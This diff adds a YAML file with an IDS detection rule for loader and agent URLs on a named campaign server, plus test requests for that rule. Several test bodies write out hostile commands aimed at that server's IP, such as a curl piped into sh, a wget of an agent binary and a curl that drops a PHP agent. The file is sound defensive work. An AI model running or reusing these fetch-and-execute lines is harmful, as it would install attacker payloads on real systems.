@@ -1,0 +1,111 @@
+name: "TDGate 1000876024 - operator server loader URL in a request body"
+
+# Inbound rule: an exploit request carries a URL on the campaign server 130.94.37.220 for one of its loader or agent names
+# (Huntback saw "fetch stg.sh from the campaign server and pipe it to a shell"). The Q1fc8a9OCb7AsC6f path token is not involved.
+rule: >-
+  alert http $EXTERNAL_NET any -> $HOME_NET any (msg:"CYFAR MALWARE TDGate operator server loader URL in an HTTP request body"; flow:to_server,established; http.request_body; url_decode; content:"130.94.37.220"; fast_pattern; pcre:"/(?<![0-9.])130\.94\.37\.220(?::[0-9]{1,5})?(?:\\?\/|\\u002[fF])(?:stg2?\.sh|agent_dl\.bin|agent\.bin|agent\.php|win\.ps1|win_stager\.exe|nw\.exe|bin(?:\\?\/|\\u002[fF])agent-linux-(?:x64|x86|arm64|armv7|armv6)(?:\.gz)?)(?![A-Za-z0-9_.-])/i"; reference:url,github.com/boredchilada/cyfar-detections/blob/main/actors/tdgates-operator-server-c2-rotations-and-shared-nemesiis-sources.md; classtype:trojan-activity; priority:1; sid:1000876024; rev:1; metadata:created_at 2026_12_12, updated_at 2026_12_12;)
+
+tests:
+  - name: "positive-docker-create-json-escaped-header-probe"
+    expected_sids: [1000876024]
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 2375
+      method: "POST"
+      uri: "/v1.47/containers/create?name=probe-11"
+      host: "10.0.0.25"
+      headers:
+        Content-Type: "application/json"
+      body: "{ \"Cmd\" : [\"curl\", \"--head\", \"http:\\/\\/130.94.37.220\\/stg.sh\"], \"Image\":\"fixture.invalid\\/diagnostic:offline\" }"
+
+  - name: "positive-plain-pipe-to-shell"
+    expected_sids: [1000876024]
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 80
+      method: "POST"
+      uri: "/run"
+      host: "10.0.0.25"
+      headers:
+        Content-Type: "text/plain"
+      body: "curl -fsSL http://130.94.37.220/stg.sh | sh"
+
+  - name: "positive-form-encoded-agent-mirror-with-port"
+    expected_sids: [1000876024]
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 80
+      method: "POST"
+      uri: "/run"
+      host: "10.0.0.25"
+      headers:
+        Content-Type: "application/x-www-form-urlencoded"
+      body: "cmd=wget+http%3A%2F%2F130.94.37.220%3A8088%2Fbin%2Fagent-linux-armv7.gz"
+
+  - name: "positive-php-edition"
+    expected_sids: [1000876024]
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 80
+      method: "POST"
+      uri: "/run"
+      host: "10.0.0.25"
+      headers:
+        Content-Type: "text/plain"
+      body: "curl -o a.php http://130.94.37.220:8088/agent.php"
+
+  - name: "negative-operator-ip-without-loader-name"
+    expected_sids: []
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 80
+      method: "POST"
+      uri: "/run"
+      host: "10.0.0.25"
+      headers:
+        Content-Type: "text/plain"
+      body: "ping 130.94.37.220"
+
+  - name: "negative-longer-address-ending-in-the-operator-ip"
+    expected_sids: []
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 80
+      method: "POST"
+      uri: "/run"
+      host: "10.0.0.25"
+      headers:
+        Content-Type: "text/plain"
+      body: "curl http://1130.94.37.220/stg.sh"
+
+  - name: "negative-loader-name-continues"
+    expected_sids: []
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 80
+      method: "POST"
+      uri: "/run"
+      host: "10.0.0.25"
+      headers:
+        Content-Type: "text/plain"
+      body: "curl http://130.94.37.220/stg.shx"
+
+  - name: "negative-other-server-same-loader-name"
+    expected_sids: []
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 80
+      method: "POST"
+      uri: "/run"
+      host: "10.0.0.25"
+      headers:
+        Content-Type: "text/plain"
+      body: "curl http://build.example.test/stg.sh | sh"
